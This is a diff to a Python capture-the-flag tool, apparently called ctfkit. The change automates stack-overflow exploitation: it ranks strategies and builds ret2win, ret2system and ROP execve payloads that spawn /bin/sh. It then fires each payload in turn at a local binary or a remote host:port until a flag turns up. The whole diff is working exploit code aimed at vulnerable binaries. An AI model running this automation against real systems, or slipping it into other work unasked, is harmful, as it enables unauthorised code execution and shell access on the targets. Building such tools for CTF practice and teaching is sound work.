@@ -40,6 +40,22 @@ def choose_strategy(sec, wins, hits):
     return "unknown"
 
 
+def runnable_strategies(sec, wins, hits):
+    """Ordered list of auto-runnable strategies to try (best first). Pure."""
+    h = set(hits)
+    overflow = ("gets" in h or "read" in h or "scanf" in h
+                or "__isoc99_scanf" in h or not sec["canary"])
+    if not overflow or sec["pie"]:
+        return []                      # leak-based cases go through the scaffold
+    out = []
+    if wins:
+        out.append("ret2win")
+    if "system" in h:
+        out.append("ret2system")
+    out.append("rop-execve")           # always worth a shot on overflow + no PIE
+    return out
+
+
 def parse_remote(remote):
     """'host:port' -> (host, int). Raises ValueError on a bad string."""
     host, sep, port = remote.rpartition(":")
@@ -83,10 +99,36 @@ def cmd_auto(path, remote=None, libc=None, off_len=200, after=None):
         generate_exploit(path, "exploit.py", host, port, libc=libc)
         return
 
-    _run(path, strat, wins, remote, off_len, after)
+    # try the headline strategy first, then fall through to the rest
+    order = runnable_strategies(sec, wins, hits)
+    if strat in order:
+        order = [strat] + [s for s in order if s != strat]
+    _run_all(path, order, wins, remote, off_len, after)
 
 
-def _run(path, strat, wins, remote, off_len, after=None):
+def _build_payload(strat, exe, rop, ret, offset, wins, p64, flat):
+    """Build the payload for one strategy, or None if it can't be built."""
+    try:
+        if strat == "ret2win":
+            return flat({offset: [p64(ret), p64(wins[0][1])]})
+        if strat == "ret2system":
+            pop_rdi = (rop.find_gadget(["pop", "rdi", "ret"]) or [0])[0]
+            binsh = next(exe.search(b"/bin/sh"), 0)
+            return flat({offset: [p64(pop_rdi), p64(binsh),
+                                  p64(ret), p64(exe.plt["system"])]})
+        if strat == "rop-execve":
+            binsh = next(exe.search(b"/bin/sh\x00"), 0)
+            try:
+                rop.execve(binsh, 0, 0)
+            except Exception:
+                pass
+            return flat({offset: rop.chain()})
+    except Exception as e:
+        warn(f"{strat}: payload build failed ({e})")
+    return None
+
+
+def _run_all(path, strategies, wins, remote, off_len, after):
     from pwn import ELF, ROP, context, flat, p64  # lazy: heavy import
     from pwn import process, remote as pwn_remote
     context.log_level = "error"
@@ -103,59 +145,37 @@ def _run(path, strat, wins, remote, off_len, after=None):
         bad("could not auto-find the overflow offset; try `ctfkit offset` / `pwn`")
         return
     good(f"offset = {offset}")
+    ret = (ROP(exe).find_gadget(["ret"]) or [0])[0]
 
-    rop = ROP(exe)
-    ret = (rop.find_gadget(["ret"]) or [0])[0]
-    try:
-        if strat == "ret2win":
-            payload = flat({offset: [p64(ret), p64(wins[0][1])]})
-        elif strat == "ret2system":
-            pop_rdi = (rop.find_gadget(["pop", "rdi", "ret"]) or [0])[0]
-            binsh = next(exe.search(b"/bin/sh"), 0)
-            payload = flat({offset: [p64(pop_rdi), p64(binsh),
-                                     p64(ret), p64(exe.plt["system"])]})
-        elif strat == "rop-execve":
-            binsh = next(exe.search(b"/bin/sh\x00"), 0)
-            try:
-                rop.execve(binsh, 0, 0)
-            except Exception:
-                pass
-            payload = flat({offset: rop.chain()})
-        else:
-            bad(f"strategy {strat} is not auto-runnable")
-            return
-    except Exception as e:
-        bad(f"could not build the payload: {e}")
-        return
-
-    try:
-        io = pwn_remote(*parse_remote(remote)) if remote else process([exe.path])
-    except Exception as e:
-        bad(f"could not start the target: {e}")
-        return
-    info(f"firing payload (after {after!r})..." if after else "firing payload...")
-    try:
-        if after:
-            io.sendlineafter(after.encode("latin-1"), payload)
-        else:
-            io.sendline(payload)
-        data = io.recvall(timeout=3)
-    except Exception as e:
-        warn(f"I/O ended ({e})")
-        data = b""
-    finally:
+    for strat in strategies:
+        rop = ROP(exe)                 # fresh chain per strategy
+        payload = _build_payload(strat, exe, rop, ret, offset, wins, p64, flat)
+        if payload is None:
+            continue
+        info(f"trying {C.BOLD}{strat}{C.RST}"
+             + (f" (after {after!r})" if after else "") + " ...")
         try:
+            io = pwn_remote(*parse_remote(remote)) if remote else process([exe.path])
+            if after:
+                io.sendlineafter(after.encode("latin-1"), payload)
+            else:
+                io.sendline(payload)
+            data = io.recvall(timeout=3)
             io.close()
-        except Exception:
-            pass
+        except Exception as e:
+            warn(f"{strat}: I/O ended ({e})")
+            continue
+        flags = find_flags(data)
+        if flags:
+            for fl in flags:
+                good(f"FLAG ({strat}): {fl}")
+            return
+        txt = data.decode("latin-1", "replace").strip()
+        if txt:
+            info(f"{strat}: no flag; output: {C.DIM}{txt[:120]}{C.RST}")
+        else:
+            info(f"{strat}: no output")
 
-    text = data.decode("latin-1", "replace").strip()
-    if text:
-        print(f"  {C.DIM}{text[:400]}{C.RST}")
-    flags = find_flags(data)
-    if flags:
-        for fl in flags:
-            good(f"FLAG: {fl}")
-    else:
-        info("no flag in the output — if it dropped a shell, add `cat flag*`,")
-        info("or the target needs a prompt handled: scaffold with `ctfkit pwn`")
+    bad("no strategy produced a flag")
+    info("it may need a leak (ret2libc), a prompt (--after), or manual work")
+    info("scaffold it:  ctfkit pwn " + path)
